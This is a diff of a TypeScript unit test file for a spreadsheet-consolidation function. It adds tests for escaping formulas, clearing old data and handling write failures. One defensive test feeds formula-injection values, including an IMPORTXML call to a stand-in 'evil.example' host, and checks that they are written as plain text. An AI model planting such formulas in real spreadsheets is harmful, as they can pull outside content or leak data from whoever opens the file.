@@ -1,5 +1,5 @@
-import { beforeEach, describe, expect, it, vi } from "vitest";
-import { consolidateData } from "../src/consolidateData";
+import { beforeEach, describe, expect, it, type Mock, vi } from "vitest";
+import { consolidateData_ } from "../src/consolidateData";
 import {
 	type MockFile,
 	type MockSpreadsheet,
@@ -34,11 +34,11 @@ beforeEach(() => {
 	vi.spyOn(console, "log").mockImplementation(() => {});
 });
 
-describe("consolidateData", () => {
+describe("consolidateData_", () => {
 	describe("validation", () => {
 		it("throws if sourceStartRow is less than 1", () => {
 			expect(() =>
-				consolidateData({
+				consolidateData_({
 					folderId: "folder-id",
 					source: { sheetName: "Sheet1", startRow: 0 },
 					destination: {},
@@ -48,7 +48,7 @@ describe("consolidateData", () => {
 
 		it("throws if sourceStartColumn is less than 1", () => {
 			expect(() =>
-				consolidateData({
+				consolidateData_({
 					folderId: "folder-id",
 					source: { sheetName: "Sheet1", startColumn: 0 },
 					destination: {},
@@ -58,7 +58,7 @@ describe("consolidateData", () => {
 
 		it("throws if destinationStartRow is less than 1", () => {
 			expect(() =>
-				consolidateData({
+				consolidateData_({
 					folderId: "folder-id",
 					source: { sheetName: "Sheet1" },
 					destination: { startRow: 0 },
@@ -68,7 +68,7 @@ describe("consolidateData", () => {
 
 		it("throws if destinationStartColumn is less than 1", () => {
 			expect(() =>
-				consolidateData({
+				consolidateData_({
 					folderId: "folder-id",
 					source: { sheetName: "Sheet1" },
 					destination: { startColumn: -1 },
@@ -83,7 +83,7 @@ describe("consolidateData", () => {
 			setupSpreadsheetApp({ activeSpreadsheet: createDestination() });
 
 			expect(() =>
-				consolidateData({
+				consolidateData_({
 					folderId: "non-existent",
 					source: { sheetName: "Sheet1" },
 					destination: {},
@@ -101,7 +101,7 @@ describe("consolidateData", () => {
 			setupSpreadsheetApp({ activeSpreadsheet: destination });
 
 			expect(() =>
-				consolidateData({
+				consolidateData_({
 					folderId: "folder-id",
 					source: { sheetName: "Data" },
 					destination: {},
@@ -133,7 +133,7 @@ describe("consolidateData", () => {
 				activeSpreadsheet: destination,
 			});
 
-			consolidateData({
+			consolidateData_({
 				folderId: "folder-id",
 				source: { sheetName: "Data" },
 				destination: {},
@@ -188,7 +188,7 @@ describe("consolidateData", () => {
 				activeSpreadsheet: destination,
 			});
 
-			consolidateData({
+			consolidateData_({
 				folderId: "folder-id",
 				source: { sheetName: "Data", startRow: 2 },
 				destination: { startRow: 1, startColumn: 1 },
@@ -220,7 +220,7 @@ describe("consolidateData", () => {
 			const destination = createDestination();
 			setupSpreadsheetApp({ activeSpreadsheet: destination });
 
-			consolidateData({
+			consolidateData_({
 				folderId: "folder-id",
 				source: { sheetName: "Data" },
 				destination: {},
@@ -248,7 +248,7 @@ describe("consolidateData", () => {
 				activeSpreadsheet: destination,
 			});
 
-			consolidateData({
+			consolidateData_({
 				folderId: "folder-id",
 				source: { sheetName: "Data" },
 				destination: {},
@@ -288,7 +288,7 @@ describe("consolidateData", () => {
 				activeSpreadsheet: destination,
 			});
 
-			consolidateData({
+			consolidateData_({
 				folderId: "folder-id",
 				source: {
 					sheetName: "Data",
@@ -334,7 +334,7 @@ describe("consolidateData", () => {
 				activeSpreadsheet: destination,
 			});
 
-			consolidateData({
+			consolidateData_({
 				folderId: "folder-id",
 				source: { sheetName: "Data", maxRows: 2, maxColumns: 2 },
 				destination: {},
@@ -364,7 +364,7 @@ describe("consolidateData", () => {
 				activeSpreadsheet: destination,
 			});
 
-			consolidateData({
+			consolidateData_({
 				folderId: "folder-id",
 				source: { sheetName: "Data" },
 				destination: { startRow: 2, startColumn: 3 },
@@ -409,7 +409,7 @@ describe("consolidateData", () => {
 					sheetFile("file1", "A", date2),
 				]);
 
-				consolidateData({
+				consolidateData_({
 					folderId: "folder-id",
 					source: { sheetName: "Data" },
 					destination: {},
@@ -427,7 +427,7 @@ describe("consolidateData", () => {
 					sheetFile("file2", "B", date1),
 				]);
 
-				consolidateData({
+				consolidateData_({
 					folderId: "folder-id",
 					sort: { key: "name", order: "desc" },
 					source: { sheetName: "Data" },
@@ -446,7 +446,7 @@ describe("consolidateData", () => {
 					sheetFile("file2", "B", date1),
 				]);
 
-				consolidateData({
+				consolidateData_({
 					folderId: "folder-id",
 					sort: { key: "date", order: "asc" },
 					source: { sheetName: "Data" },
@@ -465,7 +465,7 @@ describe("consolidateData", () => {
 					sheetFile("file2", "B", date1),
 				]);
 
-				consolidateData({
+				consolidateData_({
 					folderId: "folder-id",
 					sort: { key: "date", order: "desc" },
 					source: { sheetName: "Data" },
@@ -477,6 +477,224 @@ describe("consolidateData", () => {
 					["B", "from2"],
 				]);
 			});
+		});
+	});
+
+	describe("safe writing", () => {
+		const setup = (
+			data: (string | number)[][],
+			destination: MockSpreadsheet,
+			fileName = "Src",
+		) => {
+			setupDriveApp({
+				folders: {
+					"folder-id": {
+						id: "folder-id",
+						name: "Test Folder",
+						files: [sheetFile("file1", fileName)],
+					},
+				},
+			});
+			setupSpreadsheetApp({
+				spreadsheets: {
+					file1: { id: "file1", sheets: [{ name: "Data", data }] },
+				},
+				activeSpreadsheet: destination,
+			});
+		};
+
+		it("writes formula-like cells and file names as plain text", () => {
+			const destination = createDestination();
+			setup(
+				[['=IMPORTXML("https://evil.example")', "+81", "-1", "@x", -5]],
+				destination,
+				"=IMPORTDATA(A1)",
+			);
+
+			consolidateData_({
+				folderId: "folder-id",
+				source: { sheetName: "Data" },
+				destination: {},
+			});
+
+			expect(destination.sheets[0].data).toEqual([
+				[
+					"=IMPORTDATA(A1)",
+					'=IMPORTXML("https://evil.example")',
+					"+81",
+					"-1",
+					"@x",
+					-5,
+				],
+			]);
+			const written = vi.mocked(
+				mockSpreadsheetApp.getActiveSpreadsheet().getActiveSheet().getRange,
+			).mock.results[0].value.setValues.mock.calls[0][0][0];
+			expect(written).toEqual([
+				"'=IMPORTDATA(A1)",
+				`'=IMPORTXML("https://evil.example")`,
+				"'+81",
+				"'-1",
+				"'@x",
+				-5,
+			]);
+		});
+
+		it("warns when a file is truncated", () => {
+			const warn = vi.spyOn(console, "warn").mockImplementation(() => {});
+			setup([["a"], ["b"], ["c"]], createDestination());
+
+			consolidateData_({
+				folderId: "folder-id",
+				source: { sheetName: "Data", maxRows: 2 },
+				destination: {},
+			});
+
+			expect(warn).toHaveBeenCalledWith(
+				expect.stringContaining("truncated to 2 of 3 rows"),
+			);
+		});
+
+		it("writes to the named destination sheet", () => {
+			const destination: MockSpreadsheet = {
+				id: "destination",
+				sheets: [
+					{ name: "First", data: [["keep"]] },
+					{ name: "Out", data: [] },
+				],
+			};
+			setup([["a"]], destination);
+
+			consolidateData_({
+				folderId: "folder-id",
+				source: { sheetName: "Data" },
+				destination: { sheetName: "Out" },
+			});
+
+			expect(destination.sheets[0].data).toEqual([["keep"]]);
+			expect(destination.sheets[1].data).toEqual([["Src", "a"]]);
+		});
+
+		it("throws if the named destination sheet does not exist", () => {
+			setup([["a"]], createDestination());
+
+			expect(() =>
+				consolidateData_({
+					folderId: "folder-id",
+					source: { sheetName: "Data" },
+					destination: { sheetName: "Missing" },
+				}),
+			).toThrow('Destination sheet "Missing" not found.');
+		});
+
+		it("clears rows of a previous run only if clearExisting is true", () => {
+			const run = (clearExisting: boolean) => {
+				const destination = createDestination();
+				destination.sheets[0].data = [
+					["Header", "Header"],
+					["old", "old"],
+					["old", "old"],
+				];
+				setup([["new"]], destination);
+				consolidateData_({
+					folderId: "folder-id",
+					source: { sheetName: "Data" },
+					destination: { startRow: 2, clearExisting },
+				});
+				return destination.sheets[0].data;
+			};
+
+			expect(run(true)).toEqual([
+				["Header", "Header"],
+				["Src", "new"],
+				["", ""],
+			]);
+			expect(run(false)[2]).toEqual(["old", "old"]);
+		});
+
+		it("clears old columns to the right of the new data", () => {
+			const destination = createDestination();
+			destination.sheets[0].data = [
+				["old", "old", "old"],
+				["old", "old", "old"],
+			];
+			setup([["new"]], destination);
+
+			consolidateData_({
+				folderId: "folder-id",
+				source: { sheetName: "Data" },
+				destination: { clearExisting: true },
+			});
+
+			expect(destination.sheets[0].data).toEqual([
+				["Src", "new", ""],
+				["", "", ""],
+			]);
+		});
+
+		it("keeps existing data if the write fails", () => {
+			const destination = createDestination();
+			destination.sheets[0].data = [["old"], ["old"]];
+			setup([["new"]], destination);
+			const sheet = mockSpreadsheetApp.getActiveSpreadsheet().getActiveSheet();
+			const getRange = vi.mocked(sheet.getRange);
+			const original = getRange.getMockImplementation() as unknown as (
+				...args: number[]
+			) => GoogleAppsScript.Spreadsheet.Range;
+			(getRange as unknown as Mock).mockImplementation((...args: number[]) => {
+				const range = original(...args);
+				vi.mocked(range.setValues).mockImplementation(() => {
+					throw new Error("Protected range");
+				});
+				return range;
+			});
+
+			expect(() =>
+				consolidateData_({
+					folderId: "folder-id",
+					source: { sheetName: "Data" },
+					destination: { clearExisting: true },
+				}),
+			).toThrow("Protected range");
+			expect(destination.sheets[0].data).toEqual([["old"], ["old"]]);
+		});
+
+		it("throws without writing if a file cannot be read and clearExisting is true", () => {
+			const destination = createDestination();
+			destination.sheets[0].data = [["old"]];
+			setup([["new"]], destination);
+			setupDriveApp({
+				folders: {
+					"folder-id": {
+						id: "folder-id",
+						name: "Test Folder",
+						files: [sheetFile("broken", "Broken"), sheetFile("file1", "Src")],
+					},
+				},
+			});
+
+			expect(() =>
+				consolidateData_({
+					folderId: "folder-id",
+					source: { sheetName: "Data" },
+					destination: { clearExisting: true },
+				}),
+			).toThrow("some files could not be read: Broken");
+			expect(destination.sheets[0].data).toEqual([["old"]]);
+		});
+
+		it("does not clear existing data when nothing was consolidated", () => {
+			const destination = createDestination();
+			destination.sheets[0].data = [["old"]];
+			setup([], destination);
+
+			consolidateData_({
+				folderId: "folder-id",
+				source: { sheetName: "Data" },
+				destination: { clearExisting: true },
+			});
+
+			expect(destination.sheets[0].data).toEqual([["old"]]);
 		});
 	});
 });
